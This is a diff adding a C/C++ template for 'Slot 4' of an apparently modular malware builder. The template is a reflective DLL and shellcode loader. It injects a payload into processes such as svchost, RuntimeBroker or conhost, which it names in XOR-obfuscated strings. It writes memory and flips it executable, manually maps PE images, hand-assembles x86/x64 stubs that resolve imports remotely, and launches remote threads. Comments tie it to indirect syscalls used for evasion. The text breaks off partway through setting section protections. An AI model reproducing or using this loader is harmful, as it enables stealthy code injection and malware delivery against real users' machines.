@@ -1,0 +1,655 @@
+// Slot 4: In-Memory Reflective DLL / PIC Loader (full reflective loader)
+// - PIC path: raw shellcode RW→RX injection
+// - PE path : manual map (sections/reloc/IAT/TLS/DllMain, W^X per-section)
+// - Single remote thread resolves ALL imports via batch stub
+
+#include <psapi.h>
+#pragma comment(lib, "psapi.lib")
+
+typedef struct BASE_RELOCATION_BLOCK {
+    DWORD PageAddress;
+    DWORD BlockSize;
+} BASE_RELOCATION_BLOCK, *PBASE_RELOCATION_BLOCK;
+
+typedef struct BASE_RELOCATION_ENTRY {
+    USHORT Offset : 12;
+    USHORT Type : 4;
+} BASE_RELOCATION_ENTRY, *PBASE_RELOCATION_ENTRY;
+
+typedef BOOL(WINAPI* DLLEntry)(HINSTANCE dll, DWORD reason, LPVOID reserved);
+
+// --- internal structs for batch resolver (layout MUST match stub offsets) ---
+typedef struct { DWORD_PTR op, arg1, arg2, target; } WI_ENTRY;
+typedef struct { DWORD_PTR lla, gpa, count, items;  } WI_BLOCK;
+typedef struct { DWORD_PTR func, hinst;              } INVOKE_PARAM;
+
+// get_process_id is defined in common_utils.cpp.j2 (included in base_slot_template.cpp.j2)
+
+// ---- ctx-> primitive routing (P1-11): all remote memory/thread ops go through
+// PayloadContext so Slot 3 indirect syscalls apply. g_s4ctx set in run_stage_4.
+static PayloadContext* g_s4ctx = NULL;
+static inline LPVOID s4_vaex(HANDLE hp, LPVOID addr, SIZE_T sz, DWORD prot) {
+    return (g_s4ctx && g_s4ctx->alloc_buffer_at) ? g_s4ctx->alloc_buffer_at(hp, addr, sz, prot) : NULL;
+}
+static inline BOOL s4_wpm(HANDLE hp, LPVOID a, LPCVOID b, SIZE_T s) {
+    return (g_s4ctx && g_s4ctx->write_buffer) ? g_s4ctx->write_buffer(hp, a, b, s) : FALSE;
+}
+static inline BOOL s4_vp(HANDLE hp, LPVOID a, SIZE_T s, DWORD p, PDWORD o) {
+    return (g_s4ctx && g_s4ctx->protect_buffer) ? g_s4ctx->protect_buffer(hp, a, s, p, o) : FALSE;
+}
+static inline HANDLE s4_crt(HANDLE hp, LPVOID fn, LPVOID param) {
+    return (g_s4ctx && g_s4ctx->spawn_thread) ? g_s4ctx->spawn_thread(hp, fn, param) : NULL;
+}
+static inline BOOL s4_vfex(HANDLE hp, LPVOID a) {
+    return (g_s4ctx && g_s4ctx->free_buffer) ? g_s4ctx->free_buffer(hp, a) : FALSE;
+}
+static inline BOOL s4_rpm(HANDLE hp, LPCVOID a, LPVOID b, SIZE_T s) {
+    return (g_s4ctx && g_s4ctx->read_buffer) ? g_s4ctx->read_buffer(hp, a, b, s) : FALSE;
+}
+static inline HANDLE s4_open(DWORD access, DWORD pid) {
+    return (g_s4ctx && g_s4ctx->open_target) ? g_s4ctx->open_target(access, pid) : NULL;
+}
+
+// ---------------- helpers ----------------
+static DWORD_PTR get_export_rva(HMODULE mod, const char* name) {
+    if (!mod) return 0;
+    BYTE* b = (BYTE*)mod;
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)b;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return 0;
+    PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)(b + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return 0;
+    IMAGE_DATA_DIRECTORY exp = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT];
+    if (!exp.VirtualAddress || !exp.Size) return 0;
+    PIMAGE_EXPORT_DIRECTORY dir = (PIMAGE_EXPORT_DIRECTORY)(b + exp.VirtualAddress);
+    DWORD* names = (DWORD*)(b + dir->AddressOfNames);
+    DWORD* funcs = (DWORD*)(b + dir->AddressOfFunctions);
+    WORD*  ords  = (WORD*)(b + dir->AddressOfNameOrdinals);
+    for (DWORD i = 0; i < dir->NumberOfNames; i++)
+        if (strcmp((const char*)(b + names[i]), name) == 0)
+            return funcs[ords[i]];
+    return 0;
+}
+
+static DWORD_PTR get_remote_module_base(HANDLE hProc, const wchar_t* modname) {
+    HMODULE mods[1024]; DWORD needed = 0;
+    if (!EnumProcessModulesEx(hProc, mods, sizeof(mods), &needed, LIST_MODULES_ALL))
+        return 0;
+    DWORD n = needed / sizeof(HMODULE);
+    if (n > 1024) n = 1024;
+    for (DWORD i = 0; i < n; i++) {
+        wchar_t nm[MAX_PATH];
+        if (GetModuleBaseNameW(hProc, mods[i], nm, MAX_PATH) &&
+            _wcsicmp(nm, modname) == 0)
+            return (DWORD_PTR)mods[i];
+    }
+    return 0;
+}
+
+// Invoke a DllMain-signature function in target.
+// lpParameter = &INVOKE_PARAM{func, hinst}
+static SIZE_T build_invoke_stub(BYTE* buf) {
+#ifdef _WIN64
+    // mov rax,[rcx] ; mov rcx,[rcx+8] ; mov rdx,1 ; xor r8,r8 ; jmp rax
+    SIZE_T i = 0;
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x01;
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x49; buf[i++]=0x08;
+    buf[i++]=0x48; buf[i++]=0xC7; buf[i++]=0xC2; buf[i++]=0x01; buf[i++]=0; buf[i++]=0; buf[i++]=0;
+    buf[i++]=0x4D; buf[i++]=0x31; buf[i++]=0xC0;
+    buf[i++]=0xFF; buf[i++]=0xE0;
+    return i;
+#else
+    // mov eax,[esp+4] ; mov edx,[eax+4] ; push 0 ; push 1 ; push edx ;
+    // mov eax,[eax] ; call eax ; ret 4
+    SIZE_T i = 0;
+    buf[i++]=0x8B; buf[i++]=0x44; buf[i++]=0x24; buf[i++]=0x04;
+    buf[i++]=0x8B; buf[i++]=0x50; buf[i++]=0x04;
+    buf[i++]=0x6A; buf[i++]=0x00;
+    buf[i++]=0x6A; buf[i++]=0x01;
+    buf[i++]=0x52;
+    buf[i++]=0x8B; buf[i++]=0x00;
+    buf[i++]=0xFF; buf[i++]=0xD0;
+    buf[i++]=0xC2; buf[i++]=0x04; buf[i++]=0x00;
+    return i;
+#endif
+}
+
+// Single-thread batch resolver: ONE thread processes all LoadLibraryA + GetProcAddress.
+// lpParameter = &WI_BLOCK
+static SIZE_T build_batch_stub(BYTE* buf) {
+#ifdef _WIN64
+    SIZE_T i = 0;
+    buf[i++]=0x53;                                     // push rbx
+    buf[i++]=0x56;                                     // push rsi
+    buf[i++]=0x41; buf[i++]=0x54;                      // push r12
+    buf[i++]=0x41; buf[i++]=0x55;                      // push r13
+    buf[i++]=0x48; buf[i++]=0x89; buf[i++]=0xCB;      // mov rbx, rcx
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x73; buf[i++]=0x18; // mov rsi,[rbx+24] items
+    buf[i++]=0x4C; buf[i++]=0x8B; buf[i++]=0x6B; buf[i++]=0x10; // mov r13,[rbx+16] count
+    buf[i++]=0x4D; buf[i++]=0x31; buf[i++]=0xE4;      // xor r12, r12
+
+    SIZE_T loop_pos = i;
+    buf[i++]=0x4D; buf[i++]=0x39; buf[i++]=0xEC;      // cmp r12, r13
+    SIZE_T jge_pos = i; buf[i++]=0x7D; buf[i++]=0x00;  // jge .done
+
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x06;      // mov rax,[rsi]  op
+    buf[i++]=0x48; buf[i++]=0x85; buf[i++]=0xC0;      // test rax,rax
+    SIZE_T jnz_pos = i; buf[i++]=0x75; buf[i++]=0x00;  // jnz .gpa
+
+    // LLA branch
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x4E; buf[i++]=0x08; // mov rcx,[rsi+8]
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x03;      // mov rax,[rbx]
+    buf[i++]=0xFF; buf[i++]=0xD0;                     // call rax
+    SIZE_T jmp_store_pos = i; buf[i++]=0xEB; buf[i++]=0x00; // jmp .store
+
+    // GPA branch
+    SIZE_T gpa_pos = i;
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x4E; buf[i++]=0x08; // mov rcx,[rsi+8]
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x09;      // mov rcx,[rcx]
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x56; buf[i++]=0x10; // mov rdx,[rsi+16]
+    buf[i++]=0x48; buf[i++]=0x8B; buf[i++]=0x43; buf[i++]=0x08; // mov rax,[rbx+8] gpa
+    buf[i++]=0xFF; buf[i++]=0xD0;                     // call rax
+
+    // store
+    SIZE_T store_pos = i;
+    buf[i++]=0x4C; buf[i++]=0x8B; buf[i++]=0x5E; buf[i++]=0x18; // mov r11,[rsi+24]
+    buf[i++]=0x49; buf[i++]=0x89; buf[i++]=0x03;      // mov [r11],rax
+    buf[i++]=0x48; buf[i++]=0x83; buf[i++]=0xC6; buf[i++]=0x20; // add rsi,32
+    buf[i++]=0x49; buf[i++]=0xFF; buf[i++]=0xC4;      // inc r12
+    SIZE_T jmp_loop_pos = i; buf[i++]=0xEB; buf[i++]=0x00; // jmp .loop
+
+    // done
+    SIZE_T done_pos = i;
+    buf[i++]=0xB8; buf[i++]=0x01; buf[i++]=0x00; buf[i++]=0x00; buf[i++]=0x00; // mov eax,1
+    buf[i++]=0x41; buf[i++]=0x5D;  // pop r13
+    buf[i++]=0x41; buf[i++]=0x5C;  // pop r12
+    buf[i++]=0x5E;                 // pop rsi
+    buf[i++]=0x5B;                 // pop rbx
+    buf[i++]=0xC3;                 // ret
+
+    buf[jge_pos+1]       = (BYTE)(done_pos      - (jge_pos + 2));
+    buf[jnz_pos+1]       = (BYTE)(gpa_pos       - (jnz_pos + 2));
+    buf[jmp_store_pos+1] = (BYTE)(store_pos     - (jmp_store_pos + 2));
+    buf[jmp_loop_pos+1]  = (BYTE)((int)loop_pos - (int)(jmp_loop_pos + 2));
+    return i;
+#else
+    SIZE_T i = 0;
+    buf[i++]=0x53;                                     // push ebx
+    buf[i++]=0x56;                                     // push esi
+    buf[i++]=0x57;                                     // push edi
+    buf[i++]=0x55;                                     // push ebp
+    buf[i++]=0x8B; buf[i++]=0x5C; buf[i++]=0x24; buf[i++]=0x14; // mov ebx,[esp+20] &block
+    buf[i++]=0x8B; buf[i++]=0x73; buf[i++]=0x0C;      // mov esi,[ebx+12] items
+    buf[i++]=0x8B; buf[i++]=0x7B; buf[i++]=0x08;      // mov edi,[ebx+8]  count
+    buf[i++]=0x31; buf[i++]=0xED;                     // xor ebp, ebp
+
+    SIZE_T loop_pos = i;
+    buf[i++]=0x39; buf[i++]=0xFD;                     // cmp ebp, edi
+    SIZE_T jge_pos = i; buf[i++]=0x7D; buf[i++]=0x00;  // jge .done
+
+    buf[i++]=0x8B; buf[i++]=0x06;                     // mov eax,[esi] op
+    buf[i++]=0x85; buf[i++]=0xC0;                     // test eax,eax
+    SIZE_T jnz_pos = i; buf[i++]=0x75; buf[i++]=0x00;  // jnz .gpa
+
+    // LLA
+    buf[i++]=0xFF; buf[i++]=0x76; buf[i++]=0x04;      // push [esi+4]
+    buf[i++]=0x8B; buf[i++]=0x03;                     // mov eax,[ebx]
+    buf[i++]=0xFF; buf[i++]=0xD0;                     // call eax
+    SIZE_T jmp_store_pos = i; buf[i++]=0xEB; buf[i++]=0x00;
+
+    // GPA
+    SIZE_T gpa_pos = i;
+    buf[i++]=0x8B; buf[i++]=0x46; buf[i++]=0x04;      // mov eax,[esi+4]
+    buf[i++]=0x8B; buf[i++]=0x00;                     // mov eax,[eax]
+    buf[i++]=0xFF; buf[i++]=0x76; buf[i++]=0x08;      // push [esi+8]
+    buf[i++]=0x50;                                    // push eax
+    buf[i++]=0x8B; buf[i++]=0x43; buf[i++]=0x04;      // mov eax,[ebx+4]
+    buf[i++]=0xFF; buf[i++]=0xD0;                     // call eax
+
+    // store
+    SIZE_T store_pos = i;
+    buf[i++]=0x8B; buf[i++]=0x4E; buf[i++]=0x0C;      // mov ecx,[esi+12]
+    buf[i++]=0x89; buf[i++]=0x01;                     // mov [ecx],eax
+    buf[i++]=0x83; buf[i++]=0xC6; buf[i++]=0x10;      // add esi,16
+    buf[i++]=0x45;                                    // inc ebp
+    SIZE_T jmp_loop_pos = i; buf[i++]=0xEB; buf[i++]=0x00;
+
+    // done
+    SIZE_T done_pos = i;
+    buf[i++]=0xB8; buf[i++]=0x01; buf[i++]=0x00; buf[i++]=0x00; buf[i++]=0x00;
+    buf[i++]=0x5D; buf[i++]=0x5F; buf[i++]=0x5E; buf[i++]=0x5B;
+    buf[i++]=0xC2; buf[i++]=0x04; buf[i++]=0x00;
+
+    buf[jge_pos+1]       = (BYTE)(done_pos      - (jge_pos + 2));
+    buf[jnz_pos+1]       = (BYTE)(gpa_pos       - (jnz_pos + 2));
+    buf[jmp_store_pos+1] = (BYTE)(store_pos     - (jmp_store_pos + 2));
+    buf[jmp_loop_pos+1]  = (BYTE)((int)loop_pos - (int)(jmp_loop_pos + 2));
+    return i;
+#endif
+}
+
+static BOOL invoke_remote_dllmain(HANDLE hProc, LPVOID stub, DWORD_PTR func,
+                                  DWORD_PTR hinst, DWORD* out_code) {
+    INVOKE_PARAM p = { func, hinst };
+    LPVOID rp = s4_vaex(hProc, NULL, sizeof(p), PAGE_READWRITE);
+    if (!rp) return FALSE;
+    s4_wpm(hProc, rp, &p, sizeof(p));
+    BOOL ok = FALSE;
+    HANDLE hT = s4_crt(hProc, stub, rp);
+    if (hT) {
+        WaitForSingleObject(hT, 10000);
+        if (out_code) GetExitCodeThread(hT, out_code);
+        CloseHandle(hT);
+        ok = TRUE;
+    }
+    s4_vfex(hProc, rp);
+    return ok;
+}
+
+// ---------------- main ----------------
+void run_stage_4(PayloadContext* ctx) {
+    g_s4ctx = ctx;
+    DBG("[STAGE_4: In-Memory Reflective DLL / PIC Loader (full)]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) { DBG("[DEBUG] Payload not ready\n"); return; }
+    unsigned char* shellcode = ctx->shellcode;
+    size_t shellcode_size     = ctx->shellcode_size;
+
+    // ---- target process ----
+    const char* cfg = "{{ target_process }}";
+    char proc_name[MAX_PATH];
+    if (cfg && cfg[0] && cfg[0] != '{') {
+        strncpy(proc_name, cfg, sizeof(proc_name)-5);
+        proc_name[sizeof(proc_name)-5] = 0;
+    } else {
+        // "RuntimeBroker.exe" - Key 0x5B
+        const unsigned char enc_rt[] = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+        decode_str_simple(proc_name, enc_rt, sizeof(enc_rt), 0x5B);
+    }
+    if (!strstr(proc_name, ".exe") && !strstr(proc_name, ".EXE"))
+        strcat(proc_name, ".exe");
+
+    // svchost / RuntimeBroker / conhost - Key 0x5B (Bảng D)
+    const unsigned char enc_svchost[]  = { 0x28, 0x2d, 0x38, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_rtbrk[]    = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    const unsigned char enc_conhost[]  = { 0x38, 0x34, 0x35, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    static char cand_buf[3][MAX_PATH];
+    decode_str_simple(cand_buf[0], enc_svchost, sizeof(enc_svchost), 0x5B);
+    decode_str_simple(cand_buf[1], enc_rtbrk,   sizeof(enc_rtbrk),   0x5B);
+    decode_str_simple(cand_buf[2], enc_conhost, sizeof(enc_conhost), 0x5B);
+    const char* cand[4] = { proc_name, cand_buf[0], cand_buf[1], cand_buf[2] };
+    HANDLE hProcess = NULL;
+    DWORD  rights   = PROCESS_CREATE_THREAD | PROCESS_VM_OPERATION | PROCESS_VM_WRITE
+                    | PROCESS_VM_READ | PROCESS_QUERY_INFORMATION;
+    for (size_t c = 0; c < 4; c++) {
+        DWORD pid = get_process_id(cand[c]); if (!pid) continue;
+        HANDLE h = s4_open(rights, pid);
+        if (h) { hProcess = h; DBG("[DEBUG] Target: %s (PID %lu)\n", cand[c], pid); break; }
+    }
+    if (!hProcess) { DBG("[DEBUG] No target\n"); return; }
+
+    BOOL is_pe = (shellcode_size >= sizeof(IMAGE_DOS_HEADER)
+                  && shellcode[0]=='M' && shellcode[1]=='Z');
+
+    // ================= PIC PATH =================
+    if (!is_pe) {
+        DBG("[DEBUG] PIC shellcode path\n");
+        LPVOID rb = s4_vaex(hProcess, NULL, shellcode_size, PAGE_READWRITE);
+        if (!rb) { CloseHandle(hProcess); return; }
+        SIZE_T wr = 0;
+        if (!s4_wpm(hProcess, rb, shellcode, shellcode_size)) {
+            s4_vfex(hProcess, rb); CloseHandle(hProcess); return;
+        }
+        DWORD op = 0;
+        if (!s4_vp(hProcess, rb, shellcode_size, PAGE_EXECUTE_READ, &op)) {
+            s4_vfex(hProcess, rb); CloseHandle(hProcess); return;
+        }
+        HANDLE hT = s4_crt(hProcess, rb, NULL);
+        if (hT) { DBG("[DEBUG] PIC thread @ %p\n", rb); ctx->stage_4_ok = true; CloseHandle(hT); }
+        else    { DBG("[DEBUG] CreateRemoteThread failed: %lu\n", GetLastError()); }
+        CloseHandle(hProcess);
+        return;
+    }
+
+    // ================= REFLECTIVE DLL PATH =================
+    DBG("[DEBUG] PE path — reflective mapping\n");
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)shellcode;
+    if (dos->e_lfanew <= 0 ||
+        (size_t)dos->e_lfanew + sizeof(IMAGE_NT_HEADERS) > shellcode_size) {
+        CloseHandle(hProcess); return;
+    }
+    PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)(shellcode + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE ||
+        nt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR_MAGIC) {
+        DBG("[DEBUG] Bad PE or arch mismatch\n"); CloseHandle(hProcess); return;
+    }
+    if (nt->OptionalHeader.SizeOfImage == 0 ||
+        nt->OptionalHeader.SizeOfImage > 256u*1024*1024) {
+        DBG("[DEBUG] Invalid SizeOfImage\n"); CloseHandle(hProcess); return;
+    }
+    if (nt->OptionalHeader.SizeOfHeaders > shellcode_size) {
+        DBG("[DEBUG] Headers > file\n"); CloseHandle(hProcess); return;
+    }
+    if (!(nt->FileHeader.Characteristics & IMAGE_FILE_DLL))
+        DBG("[DEBUG] WARN: not marked DLL\n");
+
+    SIZE_T image_size = nt->OptionalHeader.SizeOfImage;
+    DWORD  entry_rva  = nt->OptionalHeader.AddressOfEntryPoint;
+
+    // ---- 1. map sections into local RVA buffer ----
+    BYTE* local_img = (BYTE*)(g_s4ctx && g_s4ctx->alloc_local
+        ? g_s4ctx->alloc_local(image_size, PAGE_READWRITE) : NULL);
+    if (!local_img) { CloseHandle(hProcess); return; }
+    memset(local_img, 0, image_size);
+    memcpy(local_img, shellcode, nt->OptionalHeader.SizeOfHeaders);
+
+    PIMAGE_SECTION_HEADER sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++, sec++) {
+        if (!sec->SizeOfRawData) continue;
+        if ((size_t)sec->PointerToRawData + sec->SizeOfRawData > shellcode_size) {
+            DBG("[DEBUG] Section %u OOB\n", i);
+            if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img); CloseHandle(hProcess); return;
+        }
+        memcpy(local_img + sec->VirtualAddress,
+               shellcode + sec->PointerToRawData, sec->SizeOfRawData);
+    }
+
+    // ---- 2. remote image ----
+    LPVOID remoteBase = s4_vaex(hProcess, NULL, image_size, PAGE_READWRITE);
+    if (!remoteBase) {
+        if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img); CloseHandle(hProcess); return;
+    }
+    DBG("[DEBUG] Remote image @ %p (0x%zX)\n", remoteBase, image_size);
+
+    // ---- 3. apply base relocations in local buffer ----
+    DWORD_PTR delta = (DWORD_PTR)remoteBase - nt->OptionalHeader.ImageBase;
+    if (delta != 0) {
+        IMAGE_DATA_DIRECTORY rd = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
+        if (rd.VirtualAddress && rd.Size) {
+            BYTE* rb = local_img + rd.VirtualAddress, *re = rb + rd.Size;
+            DWORD n_ok = 0;
+            while (rb < re) {
+                PIMAGE_BASE_RELOCATION blk = (PIMAGE_BASE_RELOCATION)rb;
+                if (blk->SizeOfBlock < sizeof(*blk)) break;
+                DWORD n = (blk->SizeOfBlock - sizeof(*blk)) / sizeof(WORD);
+                WORD* ent = (WORD*)(blk + 1);
+                for (DWORD j = 0; j < n; j++) {
+                    WORD t = ent[j] >> 12, o = ent[j] & 0xFFF;
+                    BYTE* p = local_img + blk->VirtualAddress + o;
+                    // Bounds check: entry must land fully inside local image
+                    if ((BYTE*)p < local_img || (BYTE*)p + sizeof(DWORD_PTR) > local_img + image_size)
+                        continue;
+#ifdef _WIN64
+                    // PE32+ uses DIR64 only; HIGHLOW is a 32-bit relic
+                    if (t == IMAGE_REL_BASED_DIR64) { *(DWORD_PTR*)p += delta; n_ok++; }
+#else
+                    if (t == IMAGE_REL_BASED_HIGHLOW) { *(DWORD*)p += (DWORD)delta; n_ok++; }
+                    else if (t == IMAGE_REL_BASED_HIGH) { *(WORD*)p += (WORD)delta; n_ok++; }
+#endif
+                }
+                rb += blk->SizeOfBlock;
+            }
+            DBG("[DEBUG] %u relocations applied\n", n_ok);
+        } else {
+            DBG("[DEBUG] WARN: no reloc table, delta != 0 — likely crash\n");
+        }
+    }
+
+    // ---- 4. write patched image to remote ----
+    if (!s4_wpm(hProcess, remoteBase, local_img, image_size)) {
+        DBG("[DEBUG] WPM image failed: %lu\n", GetLastError());
+        s4_vfex(hProcess, remoteBase);
+        if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img); CloseHandle(hProcess); return;
+    }
+
+    // ---- 5. target kernel32 exports ----
+    // "kernel32.dll" / "LoadLibraryA" / "GetProcAddress" - Key 0x5B (Bảng D)
+    const unsigned char enc_k32[]  = { 0x30, 0x3e, 0x29, 0x35, 0x3e, 0x37, 0x68, 0x69, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_lla[]  = { 0x17, 0x34, 0x3a, 0x3f, 0x17, 0x32, 0x39, 0x29, 0x3a, 0x29, 0x22, 0x1a };
+    const unsigned char enc_gpa[]  = { 0x1c, 0x3e, 0x2f, 0x0b, 0x29, 0x34, 0x38, 0x1a, 0x3f, 0x3f, 0x29, 0x3e, 0x28, 0x28 };
+    char s_k32[16], s_lla[32], s_gpa[32];
+    decode_str_simple(s_k32, enc_k32, sizeof(enc_k32), 0x5B);
+    decode_str_simple(s_lla, enc_lla, sizeof(enc_lla), 0x5B);
+    decode_str_simple(s_gpa, enc_gpa, sizeof(enc_gpa), 0x5B);
+    wchar_t w_k32[16];
+    MultiByteToWideChar(CP_ACP, 0, s_k32, -1, w_k32, 16);
+
+    DWORD_PTR tgt_k32 = get_remote_module_base(hProcess, w_k32);
+    HMODULE   loc_k32 = resolve_module_handle(enc_k32, sizeof(enc_k32));
+    DWORD_PTR tgt_lla = tgt_k32 ? tgt_k32 + get_export_rva(loc_k32, s_lla) : 0;
+    DWORD_PTR tgt_gpa = tgt_k32 ? tgt_k32 + get_export_rva(loc_k32, s_gpa) : 0;
+    if (!tgt_lla || !tgt_gpa) {
+        DBG("[DEBUG] kernel32 unresolved\n");
+        s4_vfex(hProcess, remoteBase);
+        if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img); CloseHandle(hProcess); return;
+    }
+
+    // ================= IMPORT RESOLUTION (batch, 1 thread) =================
+    LPVOID allocs[4096]; int n_allocs = 0;
+#define TRACK_ALLOC(p) do { if ((p) && n_allocs < 4096) allocs[n_allocs++] = (p); } while(0)
+
+    IMAGE_DATA_DIRECTORY imp_dir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
+    int wi_total = 0;
+    if (imp_dir.VirtualAddress && imp_dir.Size) {
+        PIMAGE_IMPORT_DESCRIPTOR d = (PIMAGE_IMPORT_DESCRIPTOR)(local_img + imp_dir.VirtualAddress);
+        while (d->Name) {
+            wi_total++;
+            // Bound imports (OriginalFirstThunk==0) have no INT to walk —
+            // their IAT holds pre-bound addresses, not hint/name RVAs.
+            if (d->OriginalFirstThunk) {
+                IMAGE_THUNK_DATA* t = (IMAGE_THUNK_DATA*)(local_img + d->OriginalFirstThunk);
+                while (t->u1.AddressOfData) { wi_total++; t++; }
+            }
+            d++;
+        }
+    }
+    DBG("[DEBUG] %d import work items\n", wi_total);
+
+    if (wi_total > 0) {
+        WI_ENTRY* local_items = (WI_ENTRY*)calloc(wi_total, sizeof(WI_ENTRY));
+        LPVOID r_items = s4_vaex(hProcess, NULL, wi_total * sizeof(WI_ENTRY), PAGE_READWRITE);
+        LPVOID r_block = s4_vaex(hProcess, NULL, sizeof(WI_BLOCK), PAGE_READWRITE);
+        BYTE   bstub_code[256];
+        SIZE_T bstub_len = build_batch_stub(bstub_code);
+        LPVOID r_bstub = s4_vaex(hProcess, NULL, bstub_len, PAGE_READWRITE);
+        TRACK_ALLOC(r_items); TRACK_ALLOC(r_block); TRACK_ALLOC(r_bstub);
+        if (!local_items || !r_items || !r_block || !r_bstub) {
+            DBG("[DEBUG] batch alloc failed\n");
+            if (local_items) free(local_items);
+            goto cleanup_and_fail;
+        }
+
+        s4_wpm(hProcess, r_bstub, bstub_code, bstub_len);
+        DWORD op = 0;
+        s4_vp(hProcess, r_bstub, bstub_len, PAGE_EXECUTE_READ, &op);
+
+        int idx = 0;
+        PIMAGE_IMPORT_DESCRIPTOR d = (PIMAGE_IMPORT_DESCRIPTOR)(local_img + imp_dir.VirtualAddress);
+        while (d->Name) {
+            const char* dllname = (const char*)(local_img + d->Name);
+            SIZE_T len = strlen(dllname) + 1;
+
+            LPVOID r_name = s4_vaex(hProcess, NULL, len, PAGE_READWRITE);
+            s4_wpm(hProcess, r_name, dllname, len);
+            TRACK_ALLOC(r_name);
+
+            LPVOID r_hmod = s4_vaex(hProcess, NULL, sizeof(DWORD_PTR), PAGE_READWRITE);
+            DWORD_PTR zero = 0;
+            s4_wpm(hProcess, r_hmod, &zero, sizeof(zero));
+            TRACK_ALLOC(r_hmod);
+
+            // LLA entry
+            local_items[idx].op = 0;
+            local_items[idx].arg1 = (DWORD_PTR)r_name;
+            local_items[idx].arg2 = 0;
+            local_items[idx].target = (DWORD_PTR)r_hmod;
+            idx++;
+
+            // Bound import (OriginalFirstThunk==0): IAT already contains
+            // bound addresses — no hint/name to resolve. Skip function items.
+            if (!d->OriginalFirstThunk) {
+                DBG("[DEBUG] Skipping bound import for %s\n", dllname);
+                d++;
+                continue;
+            }
+
+            IMAGE_THUNK_DATA* orig = (IMAGE_THUNK_DATA*)(local_img + d->OriginalFirstThunk);
+            DWORD iat_rva = d->FirstThunk;
+            DWORD import_i = 0;
+            while (orig->u1.AddressOfData && idx < wi_total) {
+                DWORD_PTR arg2 = 0;
+                if (orig->u1.Ordinal & IMAGE_ORDINAL_FLAG) {
+                    arg2 = (DWORD_PTR)(orig->u1.Ordinal & 0xFFFF);
+                } else {
+                    IMAGE_IMPORT_BY_NAME* ibn = (IMAGE_IMPORT_BY_NAME*)
+                        (local_img + orig->u1.AddressOfData);
+                    SIZE_T fl = strlen((char*)ibn->Name) + 1;
+                    LPVOID r_fn = s4_vaex(hProcess, NULL, fl, PAGE_READWRITE);
+                    s4_wpm(hProcess, r_fn, ibn->Name, fl);
+                    TRACK_ALLOC(r_fn);
+                    arg2 = (DWORD_PTR)r_fn;
+                }
+                local_items[idx].op     = 1;
+                local_items[idx].arg1   = (DWORD_PTR)r_hmod;
+                local_items[idx].arg2   = arg2;
+                local_items[idx].target = (DWORD_PTR)remoteBase + iat_rva
+                                          + import_i * sizeof(IMAGE_THUNK_DATA);
+                idx++; orig++; import_i++;
+            }
+            d++;
+        }
+
+        s4_wpm(hProcess, r_items, local_items, wi_total * sizeof(WI_ENTRY));
+        WI_BLOCK blk = { tgt_lla, tgt_gpa, (DWORD_PTR)wi_total, (DWORD_PTR)r_items };
+        s4_wpm(hProcess, r_block, &blk, sizeof(blk));
+        free(local_items);
+
+        HANDLE hT = s4_crt(hProcess, r_bstub, r_block);
+        DWORD ec = 0;
+        BOOL batchOk = FALSE;
+        if (hT) {
+            WaitForSingleObject(hT, 30000);
+            GetExitCodeThread(hT, &ec);
+            CloseHandle(hT);
+            batchOk = (ec == 1);
+            DBG("[DEBUG] batch resolver returned %u\n", ec);
+        } else {
+            DBG("[DEBUG] batch thread failed: %lu\n", GetLastError());
+        }
+        if (!batchOk) {
+            DBG("[DEBUG] Import resolution failed - aborting reflective load\n");
+            goto cleanup_and_fail;
+        }
+    }
+
+    // free remote scratch (image stays loaded)
+    for (int k = 0; k < n_allocs; k++)
+        if (allocs[k]) s4_vfex(hProcess, allocs[k]);
+    n_allocs = 0;
+
+    // delay-load warning
+    IMAGE_DATA_DIRECTORY delay_dir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_DELAY_IMPORT];
+    if (delay_dir.VirtualAddress && delay_dir.Size)
+        DBG("[DEBUG] WARN: delay-load imports present (%u bytes) — not resolved\n", delay_dir.Size);
+
+    // ---- 6. per-section protections ----
+    sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++, sec++) {
+        DWORD ch = sec->Characteristics, prot;
+        BOOL x = ch & IMAGE_SCN_MEM_EXECUTE;
+        BOOL r = ch & IMAGE_SCN_MEM_READ;
